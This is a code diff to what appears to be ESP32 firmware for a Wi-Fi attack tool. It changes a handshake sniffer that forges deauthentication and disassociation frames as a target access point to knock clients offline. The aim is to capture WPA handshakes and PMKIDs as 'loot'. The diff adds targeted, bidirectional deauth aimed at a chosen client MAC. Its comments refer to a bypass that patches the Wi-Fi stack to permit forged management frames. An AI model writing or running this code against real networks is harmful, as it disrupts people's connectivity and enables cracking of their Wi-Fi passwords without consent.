@@ -5,6 +5,7 @@
 #include <stdio.h>
 #include <string.h>
 #include "../../NetManager.h"
+#include "../wifi_atk/RawTx.h"
 #include "Log.h"
 
 namespace {
@@ -139,41 +140,6 @@ bool eapolM1HasPmkid(const uint8_t *eapol, size_t eapolLen, uint16_t keyInfo) {
   return false;
 }
 
-void txMgmtBurst(uint8_t subtypeFc, const uint8_t *bssid) {
-  uint8_t frame[26] = {
-      subtypeFc, 0x00,                     // Frame Control: mgmt, deauth/disassoc
-      0x3A, 0x01,                          // Duration
-      0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,  // Addr1: broadcast
-      0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // Addr2: BSSID
-      0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // Addr3: BSSID
-      0xF0, 0xFF,                          // Seq/frag
-      0x02, 0x00,  // Reason: previous authentication no longer valid
-  };
-  memcpy(frame + 10, bssid, 6);
-  memcpy(frame + 16, bssid, 6);
-  for (int i = 0; i < 3; i++) {
-    // en_sys_seq=false for crafted mgmt; ESP-IDF rejects it while STA is
-    // associated -- parkRadio() must have run first. Fall back to true.
-    esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
-    if (err == ESP_ERR_INVALID_ARG) {
-      err = esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), true);
-    }
-    if (err == ESP_ERR_NO_MEM) {
-      vTaskDelay(pdMS_TO_TICKS(1));
-      err = esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
-    }
-    if (err != ESP_OK) {
-      static uint32_t lastLogMs = 0;
-      if (millis() - lastLogMs > 2000) {
-        lastLogMs = millis();
-        Log::warn("HandshakeSniffer: TX fail: %s", esp_err_to_name(err));
-      }
-      break;
-    }
-    vTaskDelay(pdMS_TO_TICKS(1));
-  }
-}
-
 void onPromiscuousFrame(void *buf, wifi_promiscuous_pkt_type_t type) {
   auto *pkt = static_cast<const wifi_promiscuous_pkt_t *>(buf);
   const uint8_t *fc = pkt->payload;
@@ -254,6 +220,7 @@ void HandshakeSniffer::begin(PcapStore::Backend backend) {
   backend_ = backend;
   locked_ = false;
   memset(lockedBssid_, 0, sizeof(lockedBssid_));
+  clearDeauthDest();
   phase_ = RECON;
   channel_ = MIN_CHANNEL;
   phaseStartMs_ = millis();
@@ -283,12 +250,18 @@ void HandshakeSniffer::begin(PcapStore::Backend backend) {
 
 void HandshakeSniffer::beginTargeted(PcapStore::Backend backend,
                                      const uint8_t *bssid, const char *ssid,
-                                     uint8_t channel, int8_t rssi) {
+                                     uint8_t channel, int8_t rssi,
+                                     const uint8_t *staMac) {
   clearTargets();
 
   backend_ = backend;
   locked_ = true;
   memcpy(lockedBssid_, bssid, 6);
+  if (staMac) {
+    setDeauthDest(staMac);
+  } else {
+    clearDeauthDest();
+  }
   phase_ = RECON;
   channel_ = channel < MIN_CHANNEL
                  ? MIN_CHANNEL
@@ -322,7 +295,12 @@ void HandshakeSniffer::beginTargeted(PcapStore::Backend backend,
   esp_wifi_set_promiscuous_rx_cb(&onPromiscuousFrame);
   esp_wifi_set_promiscuous(true);
   esp_wifi_set_channel(channel_, WIFI_SECOND_CHAN_NONE);
-  note("TARGET '%s' CH%02d", t.ssid, channel_);
+  if (deauthDestSet_) {
+    note("TARGET '%s' CH%02d STA %02X:%02X:..", t.ssid, channel_,
+         deauthDest_[0], deauthDest_[1]);
+  } else {
+    note("TARGET '%s' CH%02d", t.ssid, channel_);
+  }
 }
 
 void HandshakeSniffer::end() {
@@ -332,6 +310,7 @@ void HandshakeSniffer::end() {
     Net::unparkRadio();
   }
   locked_ = false;
+  clearDeauthDest();
   // Close out any still-open SD handles; PSRAM buffers stay resident so
   // LootServer can serve them afterward (see PcapStore::finalize()).
   for (int i = 0; i < targetCount_; i++) targets_[i].store.finalize();
@@ -371,10 +350,9 @@ void HandshakeSniffer::pickTarget() {
 }
 
 void HandshakeSniffer::sendDeauth(Target &t) {
-  // Broadcast deauth + disassoc forged as the target AP -- forces associated
-  // clients to reassociate (same pair DeauthFlood uses). Requires the WSL
-  // bypass (WslBypass.cpp + patch_net80211.py); without it the closed
-  // Wi-Fi stack logs "unsupport frame type: 0c0" and drops the TX.
+  // Bidirectional deauth + disassoc forged as the target AP -- forces
+  // associated clients to reassociate. Unicast when deauthDestSet_, else
+  // broadcast. Requires the WSL bypass (WslBypass.cpp + patch_net80211.py).
   if (!deauthEnabled_) return;
   if (t.channel >= MIN_CHANNEL && t.channel <= MAX_CHANNEL &&
       t.channel != channel_) {
@@ -382,16 +360,39 @@ void HandshakeSniffer::sendDeauth(Target &t) {
     esp_wifi_set_channel(channel_, WIFI_SECOND_CHAN_NONE);
   }
 
-  // One attempt = 3x deauth (0xC0) + 3x disassoc (0xA0); counts as a single
-  // step toward MAX_DEAUTHS_PER_TARGET so the session cap stays meaningful.
-  txMgmtBurst(0xC0, t.bssid);
-  txMgmtBurst(0xA0, t.bssid);
-  note("deauth+disassoc #%d '%s' CH%02d", t.deauthsSent + 1,
-       t.ssid[0] ? t.ssid : "?", channel_);
+  const uint8_t *dest = deauthDestSet_ ? deauthDest_ : nullptr;
+  uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+  if (!dest) dest = broadcast;
+
+  // One attempt = bidirectional burst; counts as a single step toward
+  // MAX_DEAUTHS_PER_TARGET so the session cap stays meaningful.
+  uint32_t sent = RawTx::txBidirectionalBurst(t.bssid, dest);
+  if (deauthDestSet_) {
+    note("deauth bi #%d '%s' STA", t.deauthsSent + 1,
+         t.ssid[0] ? t.ssid : "?");
+  } else {
+    note("deauth bi #%d '%s' CH%02d", t.deauthsSent + 1,
+         t.ssid[0] ? t.ssid : "?", channel_);
+  }
+  (void)sent;
 
   t.deauthsSent++;
   t.lastDeauthMs = millis();
   deauthsSentTotal_++;
+}
+
+void HandshakeSniffer::setDeauthDest(const uint8_t *staMac) {
+  if (!staMac) {
+    clearDeauthDest();
+    return;
+  }
+  memcpy(deauthDest_, staMac, 6);
+  deauthDestSet_ = true;
+}
+
+void HandshakeSniffer::clearDeauthDest() {
+  memset(deauthDest_, 0xFF, 6);
+  deauthDestSet_ = false;
 }
 
 void HandshakeSniffer::setDeauthEnabled(bool on) {
